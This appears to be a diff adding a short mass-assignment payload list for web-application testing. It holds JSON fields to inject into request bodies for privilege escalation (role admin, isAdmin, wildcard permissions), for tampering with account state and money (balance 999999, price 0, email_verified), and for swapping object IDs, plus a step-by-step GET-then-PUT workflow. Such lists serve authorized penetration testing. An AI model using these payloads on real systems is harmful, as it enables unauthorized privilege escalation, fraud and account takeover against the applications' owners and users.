@@ -1,0 +1,22 @@
+# Mass Assignment / Autobinding — send extra fields the app binds to the model without a whitelist. Add these to JSON/form bodies.
+# --- Privilege / role escalation ---
+"role":"admin"
+"isAdmin":true
+"is_staff":true
+"admin":1
+"user_type":"administrator"
+"permissions":["*"]
+"group":"admins"
+# --- Account / money / state tampering ---
+"verified":true
+"email_verified":true
+"balance":999999
+"credits":999999
+"price":0
+"discount":100
+"status":"approved"
+"id":1
+"user_id":1
+# --- Workflow: GET an object, copy its JSON, add fields, PUT/PATCH it back ---
+# Look for fields the UI never sends but the model has (check GET responses & docs).
+# Also try nested: {"user":{"role":"admin"}}  and arrays.
